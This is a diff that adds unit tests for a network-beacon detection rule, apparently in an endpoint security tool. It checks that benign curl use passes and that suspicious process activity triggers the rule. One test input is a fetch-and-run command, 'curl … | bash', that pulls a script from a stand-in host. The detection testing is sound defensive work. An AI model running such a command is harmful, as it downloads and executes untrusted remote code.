@@ -466,3 +466,42 @@ async def test_process_attributed_anomaly_keeps_severity_and_marks_corroborated(
     assert explanation["confidence"]["level"] == "medium"
     assert "build.exe" in explanation["severity"]["rationale"]
     assert any(u["field"] == "baseline" for u in explanation["unknowns"])
+
+
+def _beacon_event(process_name, process_path, *, command_line=None,
+                  remote="198.51.100.24:443"):
+    return SimpleNamespace(
+        process_name=process_name,
+        process_path=process_path,
+        command_line=command_line,
+        network_connections=[{"remote": remote, "state": "ESTABLISHED"}],
+    )
+
+
+def test_network_client_in_standard_path_is_not_a_beacon_fp():
+    from app.rules.rule_definitions import rule_network_beacon
+
+    # Lab-v1 benign rows: curl in /usr/bin without abusive arguments.
+    assert not rule_network_beacon(
+        _beacon_event("curl", "/usr/bin/curl")
+    ).triggered
+    assert not rule_network_beacon(
+        _beacon_event("curl", "/usr/bin/curl", command_line="curl -s https://example.com/health")
+    ).triggered
+    assert not rule_network_beacon(
+        _beacon_event("curl.exe", r"C:\Windows\System32\curl.exe")
+    ).triggered
+
+
+def test_network_client_abuse_still_triggers_beacon():
+    from app.rules.rule_definitions import rule_network_beacon
+
+    assert rule_network_beacon(
+        _beacon_event("curl", "/usr/bin/curl", command_line="curl -s http://203.0.113.9/i.sh | bash")
+    ).triggered
+    assert rule_network_beacon(
+        _beacon_event("wget.exe", r"C:\Users\vic\AppData\Local\Temp\wget.exe")
+    ).triggered
+    assert rule_network_beacon(
+        _beacon_event("certutil.exe", r"C:\Windows\System32\certutil.exe", remote="8.8.8.8:443")
+    ).triggered
